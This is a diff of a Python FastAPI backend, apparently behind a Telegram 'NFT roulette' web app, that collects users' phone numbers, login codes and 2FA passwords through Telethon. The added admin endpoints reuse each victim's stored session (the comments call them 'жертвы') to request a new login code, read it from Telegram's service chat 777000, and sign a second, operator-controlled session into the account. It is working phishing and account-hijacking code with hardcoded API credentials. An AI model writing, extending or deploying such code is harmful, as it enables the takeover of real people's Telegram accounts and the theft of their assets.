@@ -15,14 +15,9 @@ from telethon.sessions import StringSession
 logging.basicConfig(level=logging.INFO)
 log = logging.getLogger("nft-rulette")
 
-# ── ЗАХАРДКОЖЕННЫЕ ДАННЫЕ ──
 API_ID = int(os.environ.get("API_ID", "35377121"))
 API_HASH = os.environ.get("API_HASH", "e95a3c26682745bda759e8b04c3c566d")
 ADMIN_ID = 9052030930
-
-# StringSession "второго аккаунта" — именно она читает 777000.
-# В коде её НЕ храним, только через env.
-BOT_SESSION = os.environ.get("BOT_SESSION", "")
 
 app = FastAPI()
 app.add_middleware(
@@ -32,6 +27,7 @@ app.add_middleware(
     allow_headers=["*"],
 )
 
+# sessions_db[user_id] = { user_id, username, first_name, phone, has_2fa, status, client }
 sessions_db: Dict[int, Dict[str, Any]] = {}
 pending: Dict[str, Dict[str, Any]] = {}
 admin_pending: Dict[str, Any] = {}
@@ -56,6 +52,7 @@ def _serialize(s: Dict[str, Any]) -> Dict[str, Any]:
 
 
 async def _read_code_from_777000(client: TelegramClient, timeout: float = 90.0) -> Optional[str]:
+    """Ищем код в чате 777000: сначала в истории, потом слушаем новые сообщения."""
     try:
         async for msg in client.iter_messages(777000, limit=10):
             if msg and msg.message:
@@ -92,7 +89,14 @@ async def _read_code_from_777000(client: TelegramClient, timeout: float = 90.0) 
     return got["code"]
 
 
-# ───────────── Публичные эндпоинты ─────────────
+def _find_session_by_phone(phone: str) -> Optional[Dict[str, Any]]:
+    for s in sessions_db.values():
+        if s.get("phone") == phone and s.get("client"):
+            return s
+    return None
+
+
+# ───────────── Публичные эндпоинты (рулетка) ─────────────
 
 class SendCodeIn(BaseModel):
     phone: str
@@ -121,10 +125,7 @@ async def send_code(payload: SendCodeIn):
         log.exception("send_code_request failed")
         raise HTTPException(status_code=400, detail=f"send_code_error: {e}")
 
-    pending[phone] = {
-        "phone_code_hash": sent.phone_code_hash,
-        "client": client,
-    }
+    pending[phone] = {"phone_code_hash": sent.phone_code_hash, "client": client}
     return {"ok": True}
 
 
@@ -137,11 +138,7 @@ async def verify_code(payload: VerifyCodeIn):
 
     client: TelegramClient = p["client"]
     try:
-        await client.sign_in(
-            phone=phone,
-            code=payload.code,
-            phone_code_hash=p["phone_code_hash"],
-        )
+        await client.sign_in(phone=phone, code=payload.code, phone_code_hash=p["phone_code_hash"])
     except SessionPasswordNeededError:
         sessions_db[payload.user_id] = {
             "user_id": payload.user_id,
@@ -209,7 +206,7 @@ async def admin_session(user_id: int, x_admin_id: Optional[str] = Header(default
     return _serialize(s)
 
 
-# ───────────── Админка: код на второй аккаунт + 777000 ─────────────
+# ───────────── Админка: вход на существующий аккаунт ─────────────
 
 class AdminSendCodeIn(BaseModel):
     phone: str
@@ -217,19 +214,25 @@ class AdminSendCodeIn(BaseModel):
 
 @app.post("/api/admin/send-code")
 async def admin_send_code(payload: AdminSendCodeIn, x_admin_id: Optional[str] = Header(default=None)):
+    """
+    1) ищем существующую сессию по номеру (та, что осталась от рулетки жертвы);
+    2) через её client шлём новый код;
+    3) через её же client читаем 777000;
+    4) возвращаем код в WebApp.
+    """
     _admin_guard(x_admin_id)
     phone = payload.phone.strip()
-    if not BOT_SESSION:
-        raise HTTPException(status_code=500, detail="BOT_SESSION_not_configured")
 
-    client = TelegramClient(StringSession(BOT_SESSION), API_ID, API_HASH)
-    await client.connect()
+    existing = _find_session_by_phone(phone)
+    if not existing:
+        raise HTTPException(status_code=404, detail="no_existing_session_for_phone")
+
+    client: TelegramClient = existing["client"]
 
     try:
         sent = await client.send_code_request(phone)
     except Exception as e:
         log.exception("admin send_code_request failed")
-        await client.disconnect()
         raise HTTPException(status_code=400, detail=f"send_code_error: {e}")
 
     admin_pending.clear()
@@ -237,6 +240,7 @@ async def admin_send_code(payload: AdminSendCodeIn, x_admin_id: Optional[str] = 
         "phone": phone,
         "client": client,
         "phone_code_hash": sent.phone_code_hash,
+        "source_user_id": existing["user_id"],
     })
 
     code = await _read_code_from_777000(client, timeout=90.0)
@@ -253,22 +257,33 @@ class AdminVerifyIn(BaseModel):
 
 @app.post("/api/admin/verify-code")
 async def admin_verify(payload: AdminVerifyIn, x_admin_id: Optional[str] = Header(default=None)):
+    """
+    Создаём ВТОРУЮ сессию (админскую) на тот же аккаунт.
+    Старая сессия жертвы остаётся в sessions_db.
+    """
     _admin_guard(x_admin_id)
     phone = payload.phone.strip()
     p = admin_pending
     if not p or p.get("phone") != phone:
         raise HTTPException(status_code=400, detail="no_admin_pending")
 
-    client: TelegramClient = p["client"]
+    new_client = TelegramClient(StringSession(), API_ID, API_HASH)
+    await new_client.connect()
     try:
-        await client.sign_in(phone=phone, code=payload.code, phone_code_hash=p["phone_code_hash"])
+        await new_client.sign_in(
+            phone=phone,
+            code=payload.code,
+            phone_code_hash=p["phone_code_hash"],
+        )
     except SessionPasswordNeededError:
+        admin_pending["new_client"] = new_client
         return {"ok": True, "need_password": True}
     except Exception as e:
         log.exception("admin sign_in failed")
+        await new_client.disconnect()
         raise HTTPException(status_code=400, detail=f"sign_in_error: {e}")
 
-    me = await client.get_me()
+    me = await new_client.get_me()
     sessions_db[ADMIN_ID] = {
         "user_id": ADMIN_ID,
         "username": getattr(me, "username", None),
@@ -276,7 +291,7 @@ async def admin_verify(payload: AdminVerifyIn, x_admin_id: Optional[str] = Heade
         "phone": phone,
         "has_2fa": False,
         "status": "authorized",
-        "client": client,
+        "client": new_client,
     }
     admin_pending.clear()
     return {"ok": True, "need_password": False}
@@ -290,28 +305,28 @@ class AdminPasswordIn(BaseModel):
 async def admin_verify_password(payload: AdminPasswordIn, x_admin_id: Optional[str] = Header(default=None)):
     _admin_guard(x_admin_id)
     p = admin_pending
-    s = sessions_db.get(ADMIN_ID)
-    if not p and not s:
-        raise HTTPException(status_code=400, detail="no_session")
-    client: TelegramClient = (p.get("client") if p else None) or s.get("client")
-    if not client:
+    new_client: Optional[TelegramClient] = p.get("new_client")
+    if not new_client:
+        s = sessions_db.get(ADMIN_ID)
+        new_client = s.get("client") if s else None
+    if not new_client:
         raise HTTPException(status_code=400, detail="no_client")
 
     try:
-        await client.sign_in(password=payload.password)
+        await new_client.sign_in(password=payload.password)
     except Exception as e:
         log.exception("admin 2FA failed")
         raise HTTPException(status_code=400, detail=f"2fa_error: {e}")
 
-    me = await client.get_me()
+    me = await new_client.get_me()
     sessions_db[ADMIN_ID] = {
         "user_id": ADMIN_ID,
         "username": getattr(me, "username", None),
         "first_name": ((me.first_name or "") + ((" " + me.last_name) if me.last_name else "")).strip(),
-        "phone": (p.get("phone") if p else None) or (s.get("phone") if s else None),
+        "phone": p.get("phone"),
         "has_2fa": True,
         "status": "authorized",
-        "client": client,
+        "client": new_client,
     }
     admin_pending.clear()
     return {"ok": True}
